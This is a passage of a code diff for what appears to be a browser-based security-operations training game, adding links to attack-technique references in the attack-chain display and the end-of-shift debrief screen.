+ return `<div class="atts">${ts.map(t=>{ const a = ATTACK[t]||['','']; return `<a class="att" href="${attURL(t)}" target="_blank" rel="noopener"><i>${esc(a[1])}</i> ${esc(t)} · ${esc(a[0])}</a>`; }).join('')}</div>`;
+}
 function chainHTML(ch){
  return `<div class="chain"><div class="chn">${esc(ch.def.name)}</div>${ch.def.steps.map((st,i)=>{
   const f = ch.fired.find(x=>x.id===st.id); let cls, lab;
@@ -5015,7 +5347,7 @@ function chainHTML(ch){
   else if (ch.skipped.includes(st.id)){ cls='blk'; lab='Blocked, but the attacker moved on'; }
   else if (!ch.stopped && i===ch.ptr && !S.breach){ cls='pend'; lab = ch.fired.length ? 'Still possible at handoff' : 'Not reached before handoff'; }
   else { cls='nev'; lab='Never happened'; }
-  return `<div class="stp ${cls}"><span class="sd"></span><div><b>${esc(st.stage)}</b><small>${lab}</small></div></div>`; }).join('')}</div>`;
+  return `<div class="stp ${cls}"><span class="sd"></span><div><b>${esc(st.stage)}</b><small>${lab}</small>${attHTML(st.id)}</div></div>`; }).join('')}</div>`;
 }
 function renderDebrief(){
  stopLoop(); dialog('');
@@ -5025,7 +5357,7 @@ function renderDebrief(){
  const contRows = fh.map(id=>`<div class="cr"><span class="m ${S.contained.has(id)?'ok':'bad'}">${S.contained.has(id)?'✓':'✗'}</span><span class="l k-${ENTS[id].kind}">${esc(ENTS[id].label)}</span><span class="n">${S.contained.has(id)?'Compromised, contained':'Compromised, still live'}</span></div>`).join('')
   + r.coll.map(id=>`<div class="cr"><span class="m bad">!</span><span class="l k-${ENTS[id].kind}">${esc(ENTS[id].label)}</span><span class="n">Innocent, contained: −${ENTS[id].cost}</span></div>`).join('');
  const reviews = [...S.alerts].sort((a,b)=>a.arrived-b.arrived).map(a=>`<div class="rv ${a.result}"><div class="rh"><span class="ri">${a.result==='ok'?'✓':a.result==='wrong'?'✗':a.result==='fatal'?'☠':'–'}</span><b>${esc(a.def.title)}</b><span class="rp">${a.result==='fatal'?'':(a.pts>0?'+':'')+a.pts}</span></div>
-  <div class="rm"><span class="${a.truth==='tp'?'tp-tag':'fp-tag'}">${a.truth==='tp'?'Real attack':'False positive'}</span> · ${clock(a.arrived)} · your call: ${a.status!=='closed'?'left open':(a.verdict==='mal'?'Malicious':'Benign')}${a.hinted?' · hint used':''}</div><p>${esc(a.def.explain)}</p></div>`).join('');
+  <div class="rm"><span class="${a.truth==='tp'?'tp-tag':'fp-tag'}">${a.truth==='tp'?'Real attack':'False positive'}</span> · ${clock(a.arrived)} · your call: ${a.status!=='closed'?'left open':(a.verdict==='mal'?'Malicious':'Benign')}${a.hinted?' · hint used':''}</div><p>${esc(a.def.explain)}</p>${a.truth==='tp'?attHTML(a.id):''}</div>`).join('');
  app.innerHTML = `<div class="scr deb">
   <div class="nn">${MODE==='probation'?'':'PRACTICE · '}SHIFT ${SC.num}${MODE==='probation'?' OF 60':''} · ${esc(SC.name).toUpperCase()} · DEBRIEF</div>
   ${probDebrief()}
